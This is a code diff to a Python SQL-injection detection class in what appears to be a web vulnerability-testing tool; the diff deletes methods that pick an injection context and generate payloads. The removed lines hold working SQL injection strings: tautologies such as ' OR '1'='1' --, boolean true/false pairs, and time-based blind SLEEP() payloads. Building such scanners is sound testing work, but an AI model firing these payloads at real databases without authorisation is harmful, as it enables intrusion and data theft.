@@ -8,10 +8,8 @@ when the page merely contains the text.
 
 from __future__ import annotations
 
-import re
 from typing import Any
 
-from tia.cap.blind import BLIND_DELAY_S
 from tia.sinks.base import Observation, Outcome
 
 
@@ -27,69 +25,6 @@ class SqliSinkClass:
 
     def channels(self) -> frozenset[str]:
         return frozenset({"sql_probe", "page", "timing", "blind"})
-
-    def context(self, site: dict[str, Any], code: str) -> str:
-        text = code or str(site.get("sink") or "")
-        lowered = text.lower()
-        if "order by" in lowered:
-            return "order_by"
-        if "limit" in lowered:
-            return "limit"
-        if "like" in lowered:
-            return "like_string"
-        # ``= ".$item`` / ``= $item`` concatenates unquoted: the value lands as a
-        # number, so the useful candidates are numeric, not quoted strings.
-        if re.search(r"=\s*[\"']?\s*\.\s*\$", text) or re.search(r"=\s*\$\w+", text):
-            return "numeric"
-        return "string_literal"
-
-    def shapes(self, context: str) -> list[str]:
-        if context == "numeric":
-            return ["numeric_or"]
-        if context == "order_by":
-            return ["order_by_subquery"]
-        return ["quote_and", "quote_or"]
-
-    def render(self, shape: str, tag: str) -> str:
-        marker = f"tia{tag}"
-        if shape == "numeric_or":
-            return f"1 OR 1=1 -- {marker}"
-        if shape == "order_by_subquery":
-            return f"(SELECT 1) -- {marker}"
-        if shape == "quote_or":
-            return f"' OR '1'='1' -- {marker}"
-        return f"' AND 1=1 -- {marker}"
-
-    def seed(
-        self,
-        site: dict[str, Any],
-        context: str,
-        tag: str,
-        payload_base: str = "",
-    ) -> list[tuple[str, str]]:
-        out: list[tuple[str, str]] = []
-        for shape in self.shapes(context):
-            out.append((shape, self.render(shape, tag)))
-        if payload_base:
-            out.append(("custom", f"{payload_base}{tag}"))
-        return out
-
-    def blind_pairs(self, context: str, tag: str) -> list[tuple[str, str, str]]:
-        """(kind, true_payload, false_payload) candidates for blind acceptance.
-
-        Both payloads carry the tag in a trailing comment so the probe can tell
-        whether the engine executed them at all before any differential counts.
-        """
-        marker = f"tia{tag}"
-        if context == "numeric":
-            return [
-                ("boolean", f"1 AND 1=1 -- {marker}", f"1 AND 1=2 -- {marker}"),
-                ("time", f"1 AND SLEEP({BLIND_DELAY_S:g}) -- {marker}", f"1 AND SLEEP(0) -- {marker}"),
-            ]
-        return [
-            ("boolean", f"' AND 1=1 -- {marker}", f"' AND 1=2 -- {marker}"),
-            ("time", f"' AND SLEEP({BLIND_DELAY_S:g}) -- {marker}", f"' AND SLEEP(0) -- {marker}"),
-        ]
 
     def accept(self, observation: Observation, context: str) -> Outcome:
         blind = observation.facts.get("blind")
